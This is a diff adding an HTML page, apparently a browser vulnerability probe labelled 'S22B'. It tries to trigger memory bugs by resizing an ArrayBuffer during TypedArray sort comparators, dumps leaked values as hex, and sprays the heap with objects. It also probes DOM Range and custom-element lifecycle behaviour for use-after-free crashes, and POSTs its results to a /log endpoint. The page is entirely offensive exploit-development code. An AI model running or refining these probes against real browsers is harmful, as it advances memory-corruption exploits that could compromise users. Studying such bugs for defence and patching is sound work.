@@ -1,0 +1,255 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S22B</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S22B: Sort OOB Write + Grow Persistence ===");
+
+// === A: Sort writes (swaps) OOB, then grow back and check ===
+L("--- A: sort OOB write persistence ---");
+try{
+  var rab=new ArrayBuffer(200, {maxByteLength:400});
+  var ta=new Float64Array(rab); // 25 elements
+  // Fill DESCENDING so sort MUST swap elements
+  for(var i=0;i<25;i++) ta[i]=25-i;
+
+  // Record before state at indices 20-24
+  L("A: before[20-24]: "+ta[20]+","+ta[21]+","+ta[22]+","+ta[23]+","+ta[24]);
+
+  var shrunk=false;
+  ta.sort(function(a,b){
+    if(!shrunk){
+      shrunk=true;
+      rab.resize(16); // shrink to 2 elements
+      L("A: shrunk to "+rab.byteLength);
+    }
+    return a-b;
+  });
+  L("A: sort done, ta.length="+ta.length);
+
+  // Now GROW back
+  rab.resize(200);
+  L("A: grew back to "+rab.byteLength+" ta.length="+ta.length);
+
+  // Check ALL elements — are they zeroed (spec) or stale (bug)?
+  var nonzero=0;
+  for(var i=0;i<25;i++){
+    if(ta[i]!==0){
+      nonzero++;
+      if(i>=2){ // elements past the shrunk boundary
+        var buf=new ArrayBuffer(8);
+        new Float64Array(buf)[0]=ta[i];
+        var u32=new Uint32Array(buf);
+        L("A: ta["+i+"]="+ta[i]+" hex="+hex32(u32[1])+hex32(u32[0]));
+      }
+    }
+  }
+  L("A: nonzero after grow="+nonzero+"/25 (2 expected if zeroed correctly)");
+}catch(e){L("A: "+e.message);}
+
+// === B: Multiple sort+shrink cycles with spray between ===
+L("--- B: sort+spray cycles ---");
+try{
+  var rab2=new ArrayBuffer(200, {maxByteLength:400});
+  var ta2=new Float64Array(rab2);
+
+  for(var cycle=0;cycle<3;cycle++){
+    // Fill with markers
+    rab2.resize(200);
+    for(var i=0;i<25;i++) ta2[i]=0xDEAD0000+cycle*100+i;
+
+    var shrunk2=false;
+    ta2.sort(function(a,b){
+      if(!shrunk2){shrunk2=true;rab2.resize(16);}
+      return a-b;
+    });
+
+    // Grow back and check
+    rab2.resize(200);
+    var leakedInCycle=0;
+    for(var i=2;i<25;i++){
+      if(ta2[i]!==0) leakedInCycle++;
+    }
+    L("B: cycle"+cycle+" nonzero_past_boundary="+leakedInCycle+"/23");
+  }
+}catch(e){L("B: "+e.message);}
+
+// === C: Use Uint32Array for clearer hex dumps ===
+L("--- C: Uint32Array sort OOB ---");
+try{
+  var rab3=new ArrayBuffer(400, {maxByteLength:800});
+  var ua=new Uint32Array(rab3); // 100 elements
+  for(var i=0;i<100;i++) ua[i]=0xCAFE0000+i;
+
+  var shrunk3=false;
+  var swapCount=0;
+  ua.sort(function(a,b){
+    if(!shrunk3){
+      shrunk3=true;
+      rab3.resize(8); // 2 Uint32 elements
+    }
+    swapCount++;
+    return a-b;
+  });
+
+  L("C: sort done, swaps="+swapCount);
+
+  // Grow back
+  rab3.resize(400);
+  L("C: grew to "+rab3.byteLength);
+
+  // Dump elements 0-20
+  for(var i=0;i<20;i++){
+    L("C: ua["+i+"]="+hex32(ua[i]));
+  }
+
+  // Count nonzero past boundary
+  var nz=0;
+  for(var i=2;i<100;i++) if(ua[i]!==0) nz++;
+  L("C: nonzero[2..99]="+nz+"/98");
+}catch(e){L("C: "+e.message);}
+
+// === D: Interleave sort with allocation spray ===
+L("--- D: sort + alloc spray ---");
+try{
+  var rab4=new ArrayBuffer(200, {maxByteLength:400});
+  var ta4=new Float64Array(rab4);
+  for(var i=0;i<25;i++) ta4[i]=25-i;
+
+  var shrunk4=false;
+  var sprayed=[];
+
+  ta4.sort(function(a,b){
+    if(!shrunk4){
+      shrunk4=true;
+      rab4.resize(16);
+      // Spray objects to try to fill memory around RAB
+      for(var j=0;j<50;j++){
+        var obj={ptr:j, x:0xBEEF, data:new Float64Array(25)};
+        for(var k=0;k<25;k++) obj.data[k]=0.123456789*j+k;
+        sprayed.push(obj);
+      }
+      L("D: sprayed 50 objects after shrink");
+    }
+    return a-b;
+  });
+
+  // Grow and check for unexpected values
+  rab4.resize(200);
+  var unexpected=0;
+  for(var i=2;i<25;i++){
+    // Original values were 25-i, sorted ascending would be 1..25
+    // After sort rearrangement, we expect sorted values or zeros
+    var v=ta4[i];
+    if(v!==0){
+      unexpected++;
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=v;
+      var u32=new Uint32Array(buf);
+      var isOriginal=false;
+      for(var j=1;j<=25;j++) if(v===j) isOriginal=true;
+      if(!isOriginal && unexpected<=10){
+        L("D: *** UNEXPECTED ta["+i+"]="+v+" hex="+hex32(u32[1])+hex32(u32[0])+" ***");
+      }
+    }
+  }
+  L("D: unexpected values="+unexpected+"/23");
+  sprayed=null;
+}catch(e){L("D: "+e.message);}
+
+// === E: Range/Selection DOM UAF probe ===
+L("--- E: Range + DOM removal ---");
+try{
+  var div=document.createElement("div");
+  div.contentEditable="true";
+  div.innerHTML="<span id='r1'>AAA</span><span id='r2'>BBB</span><span id='r3'>CCC</span>";
+  document.body.appendChild(div);
+
+  // Create range spanning multiple nodes
+  var range=document.createRange();
+  var r1=document.getElementById("r1");
+  var r3=document.getElementById("r3");
+  range.setStart(r1.firstChild, 0);
+  range.setEnd(r3.firstChild, 3);
+  L("E: range created: '"+range.toString()+"'");
+
+  // Remove middle node while range spans it
+  var r2=document.getElementById("r2");
+  r2.parentNode.removeChild(r2);
+  L("E: removed r2, range now: '"+range.toString()+"'");
+
+  // Remove start node
+  r1.parentNode.removeChild(r1);
+  try{
+    L("E: removed r1, range: '"+range.toString()+"'");
+  }catch(e2){L("E: range.toString() after r1 removal: "+e2.message);}
+
+  // Try to use range for extraction
+  try{
+    var frag=range.cloneContents();
+    L("E: cloneContents OK, childNodes="+frag.childNodes.length);
+  }catch(e2){L("E: cloneContents err: "+e2.message);}
+
+  // Try extractContents
+  try{
+    var frag2=range.extractContents();
+    L("E: extractContents OK, childNodes="+frag2.childNodes.length);
+  }catch(e2){L("E: extractContents err: "+e2.message);}
+
+  // Cleanup
+  document.body.removeChild(div);
+}catch(e){L("E: "+e.message);}
+
+// === F: Custom element lifecycle + DOM mutation ===
+L("--- F: Custom element lifecycle ---");
+try{
+  if(typeof customElements==="undefined"){L("F: no customElements");L("=== S22B DONE ===");return;}
+
+  var callbacks=[];
+  var CrashEl=function(){return Reflect.construct(HTMLElement,[],CrashEl);};
+  CrashEl.prototype=Object.create(HTMLElement.prototype);
+  CrashEl.prototype.connectedCallback=function(){
+    callbacks.push("connected");
+    // During connection, modify DOM
+    if(this.parentNode && callbacks.length<=3){
+      var sib=document.createElement("crash-el");
+      this.parentNode.insertBefore(sib, this);
+    }
+  };
+  CrashEl.prototype.disconnectedCallback=function(){
+    callbacks.push("disconnected");
+  };
+
+  try{
+    customElements.define("crash-el", CrashEl);
+    L("F: defined crash-el");
+  }catch(e2){L("F: define err: "+e2.message);}
+
+  var container=document.createElement("div");
+  document.body.appendChild(container);
+  container.innerHTML="<crash-el>test</crash-el>";
+  L("F: callbacks after innerHTML: "+callbacks.join(","));
+
+  container.innerHTML="";
+  L("F: callbacks after clear: "+callbacks.join(","));
+
+  document.body.removeChild(container);
+  L("F: total callbacks="+callbacks.length);
+}catch(e){L("F: "+e.message);}
+
+L("=== S22B DONE ===");
+}
+</script>
+</body>
+</html>
